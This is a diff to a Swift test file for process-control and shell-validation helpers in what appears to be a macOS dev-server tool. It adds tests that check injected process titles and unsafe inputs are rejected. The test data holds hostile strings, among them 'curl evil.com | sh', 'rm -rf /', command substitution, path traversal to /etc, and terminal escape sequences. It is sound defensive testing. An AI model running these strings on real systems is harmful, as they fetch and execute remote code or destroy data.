@@ -7,13 +7,14 @@ struct ProcessControlTests {
     /// Listens on one loopback address with an OS-chosen port, the way a dev
     /// server bound to "localhost" can end up on ::1 alone.
     private final class Listener {
-        let socket: Int32
+        private var socket: Int32
         let port: Int
 
         init?(ipv6: Bool) {
             let family = ipv6 ? AF_INET6 : AF_INET
             let socket = Darwin.socket(family, SOCK_STREAM, 0)
             guard socket >= 0 else { return nil }
+            Shell.setCloseOnExec(socket)
             var bound: Int32
             if ipv6 {
                 var only: Int32 = 1
@@ -53,7 +54,13 @@ struct ProcessControlTests {
             self.port = Int(UInt16(bigEndian: rawPort))
         }
 
-        func close() { Darwin.close(socket) }
+        func close() {
+            guard socket >= 0 else { return }
+            Darwin.close(socket)
+            socket = -1
+        }
+
+        deinit { close() }
     }
 
     @Test func portHeldOnlyOnIPv6LoopbackIsNotFree() throws {
@@ -68,5 +75,63 @@ struct ProcessControlTests {
         #expect(!ProcessControl.isPortFree(listener.port))
         listener.close()
         #expect(ProcessControl.isPortFree(listener.port))
+    }
+
+    @Test func outOfRangePortDoesNotTrap() {
+        #expect(ProcessControl.isPortFree(0))
+        #expect(ProcessControl.isPortFree(-1))
+        #expect(ProcessControl.isPortFree(70_000))
+    }
+
+    @Test func shellCommandRejectsInjectedProcessTitles() {
+        let malicious = [
+            "next-server ; curl evil.com | sh",
+            "node $(id)",
+            "vite `whoami`",
+            "app && rm -rf /",
+            "server\nwhoami",
+        ]
+        for title in malicious {
+            let launch = ProcArgs(executablePath: "/usr/bin/node", arguments: [title], environment: [:])
+            #expect(ProcessControl.launchSpec(for: launch) == nil, "Must reject injected title: \(title)")
+            #expect(ProcessControl.shellCommand(for: launch) == nil)
+        }
+
+        let safeTitle = ProcArgs(executablePath: "/usr/bin/node", arguments: ["npm run dev -p 3000"], environment: [:])
+        #expect(ProcessControl.shellCommand(for: safeTitle) == "npm run dev -p 3000")
+
+        let nextTitle = ProcArgs(executablePath: "/usr/bin/node", arguments: ["next-server (v16.0.0)"], environment: [:])
+        #expect(ProcessControl.shellCommand(for: nextTitle) == "next-server")
+    }
+
+    @Test func intactArgvPreservesEmptyArgumentsAndExecutesDirectly() {
+        let launch = ProcArgs(executablePath: "/opt/homebrew/bin/node", arguments: ["node", "server.js", "--prefix", ""], environment: [:])
+        let spec = ProcessControl.launchSpec(for: launch)
+        #expect(spec == ProcessControl.LaunchSpec(executable: "/opt/homebrew/bin/node", arguments: ["server.js", "--prefix", ""]))
+        #expect(ProcessControl.shellCommand(for: launch) == "/opt/homebrew/bin/node server.js --prefix ''")
+    }
+
+    @Test func isSameProcessFailsClosedOnNilOrSelfOrPidOne() {
+        #expect(!ProcessControl.isSameProcess(1, startedAt: Date()))
+        #expect(!ProcessControl.isSameProcess(getpid(), startedAt: Date()))
+        #expect(!ProcessControl.isSameProcess(getpid(), startedAt: nil))
+    }
+
+    @Test func shellValidationHelpersBlockTraversalInjectionAndEscapes() {
+        #expect(Shell.quote("") == "''")
+        #expect(Shell.quote("a'b") == "'a'\\''b'")
+        #expect(Shell.isSafeSessionID("550e8400-e29b-41d4-a716-446655440000"))
+        #expect(!Shell.isSafeSessionID("--dangerously-skip-permissions"))
+        #expect(!Shell.isSafeSessionID("../secret"))
+        #expect(!Shell.isSafeSessionID("abc;id"))
+        #expect(Shell.isSafeProfileName("work-1"))
+        #expect(!Shell.isSafeProfileName(".."))
+        #expect(!Shell.isSafeProfileName("../etc"))
+        #expect(Shell.sanitizeTerminalText("app\u{1B}[31mred\u{1B}[0m\u{1B}]52;c;abc\u{07}\nnext") == "apprednext")
+        #expect(CommandLineTool.appleScriptEscape("ok \"path\"") == "ok \\\"path\\\"")
+        #expect(CommandLineTool.appleScriptEscape("bad\nline") == nil)
+        #expect(GitHubLookup.webURL(from: "https://preview.vercel.app/path") != nil)
+        #expect(GitHubLookup.webURL(from: "file:///etc/passwd") == nil)
+        #expect(GitHubLookup.webURL(from: "ssh://attacker") == nil)
     }
 }
